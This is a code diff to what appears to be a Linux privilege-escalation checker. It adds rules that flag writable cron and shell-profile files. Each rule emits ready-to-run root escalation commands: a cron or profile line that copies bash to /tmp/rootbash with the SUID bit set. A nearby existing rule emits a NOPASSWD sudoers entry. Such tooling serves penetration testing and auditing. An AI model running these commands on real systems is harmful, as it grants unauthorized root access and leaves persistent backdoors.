@@ -238,6 +238,23 @@ def rule_writable(ev: dict) -> list[Finding]:
                 severity="critical", confidence="firm",
                 summary="Add a NOPASSWD rule for your user.",
                 commands=[f"echo '$(whoami) ALL=(ALL) NOPASSWD: ALL' >> {p}", "sudo /bin/bash"]))
+        elif p == "/etc/crontab" or p.startswith(("/etc/cron.d", "/etc/cron.hourly",
+                "/etc/cron.daily", "/etc/cron.weekly", "/etc/cron.monthly")):
+            out.append(Finding(
+                id=f"writable-cron-{_basename(p)}", title=f"writable {p} -> add a root cron job",
+                severity="critical", confidence="firm",
+                summary=f"You can write to {p}; schedule your own command to run as root.",
+                commands=[f"echo '* * * * * root cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash' >> {p}"
+                          if p == "/etc/crontab" else
+                          f"echo '* * * * * root cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash' > {p}/rc",
+                          "# wait a minute, then: /tmp/rootbash -p"]))
+        elif p.startswith("/etc/profile.d/") or p in ("/etc/profile", "/etc/bash.bashrc"):
+            out.append(Finding(
+                id=f"writable-profile-{_basename(p)}", title=f"writable {p} -> runs when root logs in",
+                severity="high", confidence="likely",
+                summary=f"{p} is sourced for interactive shells; your line runs as root the next time "
+                        "root logs in or opens a shell.",
+                commands=[f"echo 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash' >> {p}"]))
         elif p == "/etc/ld.so.preload" or p.startswith("/etc/ld.so.conf"):
             out.append(Finding(
                 id="writable-ld-preload", title=f"writable {p} -> root via preloaded library",
